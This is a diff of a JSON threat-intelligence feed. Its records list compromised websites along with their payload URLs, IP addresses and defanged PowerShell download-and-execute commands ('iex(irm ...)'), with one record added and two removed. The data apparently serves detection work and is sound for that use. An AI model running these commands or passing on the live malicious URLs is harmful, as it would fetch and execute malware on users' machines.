@@ -1,5 +1,31 @@
 [
   {
+    "UrlDomain": "24atllocksmithllc.com",
+    "DeliveryUrl": [
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "106.0.62.77"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://ballardinteractive[.]com/OT >nul\";iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxjkybzg06l90omlgufg6y5h",
+    "ScannedAt": "2026-12-11T22:51:18.530000+00:00"
+  },
+  {
     "UrlDomain": "ninjacart.com",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -11684,53 +11710,5 @@
     ],
     "ReportId": "cmx6rq8680dcd0omlpiphsg73",
     "ScannedAt": "2026-12-02T23:39:57.335000+00:00"
-  },
-  {
-    "UrlDomain": "f3martelinho.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917"
-    ],
-    "IP": [
-      "186.234.81.13"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917"
-    ],
-    "ReportId": "cmx6pyowg0dbk0oml4j79luaz",
-    "ScannedAt": "2026-12-02T22:50:33.052000+00:00"
-  },
-  {
-    "UrlDomain": "ulphatraining.com",
-    "DeliveryUrl": [
-      "hotelcapodistella-elba.com"
-    ],
-    "PayloadUrl": [
-      "https://hotelcapodistella-elba.com/KpV",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "160.153.0.45"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://hotelcapodistella-elba.com/KpV",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmx6pybg80da70omlovefww27",
-    "ScannedAt": "2026-12-02T22:50:15.613000+00:00"
   }
 ]
